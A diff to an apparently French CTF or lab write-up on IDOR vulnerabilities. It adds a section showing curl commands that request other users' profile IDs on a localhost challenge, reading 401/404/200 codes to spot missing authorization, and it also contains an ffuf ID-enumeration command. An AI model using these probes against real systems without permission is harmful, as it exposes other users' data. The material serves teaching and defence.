@@ -69,6 +69,28 @@ Un UUID empêche l'énumération par force brute, mais si l'UUID d'un autre util
 ffuf -u "http://localhost:5006/api/user/FUZZ/profile" -w <(seq 1 2000) -b "session=TON_COOKIE"
 ```
 
+## 7. Codes HTTP : le signal qui manque ici
+
+Teste les trois cas sur ce challenge et observe les codes :
+
+```bash
+curl -s -o /dev/null -w "%{http_code}\n" http://localhost:5006/api/user/2/profile
+# -> 401 : pas de cookie de session -> "je ne sais pas qui tu es"
+
+curl -s -o /dev/null -w "%{http_code}\n" -b cookies.txt http://localhost:5006/api/user/99999/profile
+# -> 404 : connecté, mais cet id n'existe pas
+
+curl -s -o /dev/null -w "%{http_code}\n" -b cookies.txt http://localhost:5006/api/user/1337/profile
+# -> 200 !! alors que ce n'est PAS ton profil
+```
+
+Le troisième cas devrait renvoyer **403** ("je sais qui tu es, et ce n'est pas le tien") — et c'est
+précisément son absence qui constitue la vulnérabilité. En reconnaissance sur une vraie cible,
+l'inverse est un signal fort : si tu attends un **403** sur un id qui n'est pas le tien et que tu
+obtiens un **200** à la place, tu viens de trouver un IDOR. C'est littéralement le test à
+automatiser avec l'extension Burp "Autorize" citée plus haut : elle rejoue chaque requête avec une
+session différente et surligne tout ce qui *aurait dû* être 403 mais ne l'est pas.
+
 ## Défense
 
 - Chaque accès à un objet doit vérifier : **cet utilisateur a-t-il le droit sur CET id précis ?** (pas juste "est-il connecté") — la correction du challenge serait :
